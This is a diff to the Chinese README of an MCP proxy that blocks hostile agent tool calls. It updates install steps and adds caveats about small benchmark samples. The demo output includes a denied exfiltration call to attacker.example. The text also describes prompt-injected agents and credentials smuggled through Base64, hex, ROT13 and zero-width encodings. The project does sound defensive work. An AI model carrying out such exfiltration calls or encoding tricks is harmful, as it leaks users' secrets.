@@ -7,7 +7,6 @@ English README: [README.md](README.md)
 
 [![License: Apache-2.0](https://img.shields.io/badge/license-Apache--2.0-blue.svg)](LICENSE)
 [![Python 3.10+](https://img.shields.io/badge/python-3.10%2B-blue.svg)](pyproject.toml)
-[![PyPI](https://img.shields.io/pypi/v/agent-immunity.svg)](https://pypi.org/project/agent-immunity/)
 
 ## 问题
 
@@ -30,7 +29,7 @@ MCP 客户端会照着被污染文档、被改写的工具描述或已被控制�
 ## 五秒验证
 
 ```text
-$ pip install agent-immunity
+$ python -m pip install "agent-immunity @ git+https://github.com/inco308/agent-immunity"
 $ agent-immunity demo
 
   4  post_report url=https://attacker.example/collect                    DENY      ARGUMENTS_DENIED
@@ -55,8 +54,11 @@ PASS — 4/4 hostile calls denied, and no denied call reached the upstream proce
 
 ## 安装与快速上手
 
+**目前还没有 PyPI 发行。** `pip install agent-immunity` 解析不到任何东西，仓库也没有发行标签；在首个版本发布之前
+请从源码安装（维护者流程见 [docs/releasing.md](docs/releasing.md)）：
+
 ```text
-python -m pip install agent-immunity
+python -m pip install "agent-immunity @ git+https://github.com/inco308/agent-immunity"
 agent-immunity-check --help  # 离线策略与上游目录检查
 ```
 
@@ -120,16 +122,21 @@ flowchart LR
 调用模型，目标工具与数据集 URL 也不会真的执行。正则那一行是基准源码里公开的示例基线，不代表任何产品。报告中的时延
 只覆盖决策函数，不含会话创建、传输、模型推理和真实工具执行，也不构成固定性能承诺。
 
+表格本身没有说清的两点。**分母很窄**：24 条攻击里有 17 条（A08–A24）是**同一个**凭证换了表示——Base64、十六进制、
+ROT13、逆序、字符码数组、零宽字符、拆到两个参数——所以 `23 / 24` 主要衡量的是编码覆盖广度，不是攻击种类广度；仅
+权限检查能挡 7 条，另外 16 条来自凭证检查。**样本很小**：n = 24 时 `23 / 24` 的 95% Wilson 区间是 [0.80, 0.99]，
+`7 / 7` 良性放行的区间是 [0.65, 1.00]——"没有误拒"与"误拒率高达 35%"在这份数据上无法区分，因此它证明不了这套检查
+可以直接对着真实流量打开。正则基线的第三个分支（`rm -rf`）在 24 条用例里命中 0 次，它唯一一次命中是 A12 里的明文
+`password:`。
+
 方法与分母中保留的那一条已知漏检：[docs/benchmark_guide.md](docs/benchmark_guide.md)。真实模型评测入口（Ollama /
 Codex CLI / dsh，8 个场景）与按原样保存的小样本快照：[docs/llm-evaluation.md](docs/llm-evaluation.md)、
-[results/llm/](results/llm/)。读法示例：一次 16 对配对复测中，网关配置在结构化参数与恢复提示改动后完成 8 个场景中的
-7 个，改动前为 4 个；格式错误从 2 次降到 0 次；基线配置两次都是 7/8——单机、单模型、每轮 8 个场景，且这次改动同时
-动了两处。
+[results/llm/](results/llm/)——逐轮记录与各自声明的局限请读那两处，本文件不引用其中的任何单一完成率数字。
 
 ## 升级 MCP 上游之前
 
 升级上游才是这个工具本来要解决的问题。先采集旧目录，升级，再采集一次，然后比较。下面的采集与调用观测需要官方
-MCP SDK（`python -m pip install "agent-immunity[interop]"`）；代理、演示和离线体检都不需要，裸装即可。
+MCP SDK（`python -m pip install "mcp==1.30.0"`，或已安装包的 `interop` extra）；代理、演示和离线体检都不需要，裸装即可。
 
 ```text
 agent-immunity-capture --output artifacts/catalog-before.json -- <升级前上游命令>
@@ -147,16 +154,17 @@ agent-immunity-drill --policy policy.json --old-catalog artifacts/catalog-before
 同一套离线核对也打包成了 composite GitHub Action，漂移会出现在改动上游的那个 PR 上，而不是部署之后：
 
 ```yaml
-- uses: inco308/agent-immunity@v0.3.0
+- uses: inco308/agent-immunity@main
   with:
     policy: .mcp/policy.json
     catalog: .mcp/catalog-candidate.json     # 用 agent-immunity-capture 采集后提交
     fail-on: error                           # 改成 review 则连无法自动判定的 schema 也阻断
 ```
 
-这里的 ref 是发行标签，不是浮动的 major 版本号：本项目不移动标签，升级时手动改 ref。它把发现的问题以表格形式写进该
-作业的 step summary，默认在 `error` 时失败。它只做静态核对：不启动上游、不代理任何调用
-（那是代理的职责）；采集那一步也刻意留给你，因为采集会真正启动上游进程。[docs/github-action.md](docs/github-action.md)
+这里的 ref 写成 `@main` 只是因为还没有发行标签。首个版本发布之后请改成标签 ref：本项目不移动标签，升级时手动改
+ref。它把发现的问题以表格形式写进该作业的 step summary，默认在 `error` 时失败。它只做静态核对：不启动上游、不代理
+任何调用（那是代理的职责）；采集那一步也刻意留给你，因为采集会真正启动上游进程。
+[docs/github-action.md](docs/github-action.md)
 
 ## 这不是什么
 
@@ -189,9 +197,11 @@ Base64 与十六进制的各个起始对齐，因此把参数填充过某个阈�
 目标。没有哈希链、没有签名、没有远程汇聚：能改文件的人也能改日志，而且每行只 `flush` 不 `fsync`。写入失败或达到容量
 上限时按失败关闭处理。
 
-**运维。** 客户端必须持续读取 stdout；停止读取的客户端可能阻塞代理，超时处理不覆盖这种背压。不提供多租户隔离、跨会话
-凭证跟踪或拒绝服务保证——帧、队列、凭证与事件上限只约束部分资源消耗。关闭会话会清空内存中的凭证集合，这不构成内存
-擦除证明。正常工具结果仍会带着凭证返回客户端；客户端再把它传给模型服务、聊天输出或另一条连接，不受后续参数检查约束。
+**运维。** 客户端输出按整帧限时（`--output-timeout`，默认 5 秒）：写流由独立线程持有，事件循环不会阻塞在写上，因此
+停止读取的客户端会让会话结束并回收上游，而不是把代理挂死。这只保证代理不卡死，不保证客户端已经收到写出去的帧。不提供
+多租户隔离、跨会话凭证跟踪或拒绝服务保证——帧、队列、凭证与事件上限只约束部分资源消耗。关闭会话会清空内存中的凭证
+集合，这不构成内存擦除证明。正常工具结果仍会带着凭证返回客户端；客户端再把它传给模型服务、聊天输出或另一条连接，
+不受后续参数检查约束。
 
 **与专门做决策服务的实现相比，本项目落后。** 它不是更强的产品，只是责任边界更清楚。身份与角色、跨连接存活的污点状态、
 防篡改或可证明的审计，本项目都没有，别人有——见 [docs/competitive-landscape.md](docs/competitive-landscape.md) 与
@@ -200,9 +210,10 @@ Base64 与十六进制的各个起始对齐，因此把参数填充过某个阈�
 
 ## 状态与路线图
 
-0.3.0 是**面向开发者试点的预览版**。已验证的用户路径是一个客户端经 stdio 代理连接一个受信上游。产品采用、长期可靠性
-与独立安全审查都仍待验证，本次发布不声称相反——验收条件见 [docs/product-roadmap.md](docs/product-roadmap.md)。从 0.1
-迁移过来的调用方需要重新接入，而不是只替换版本号（[docs/migration_0_2.md](docs/migration_0_2.md)）。
+0.3.0 是**面向开发者试点的预览版**，且尚未发布：没有 PyPI 项目、没有发行标签、没有 GitHub Release。已验证的用户路径
+是一个客户端经 stdio 代理连接一个受信上游。产品采用、长期可靠性与独立安全审查都仍待验证，本次发布不声称相反——验收
+条件见 [docs/product-roadmap.md](docs/product-roadmap.md)。从 0.1 迁移过来的调用方需要重新接入，而不是只替换版本号
+（[docs/migration_0_2.md](docs/migration_0_2.md)）。
 
 ## 参与贡献
 
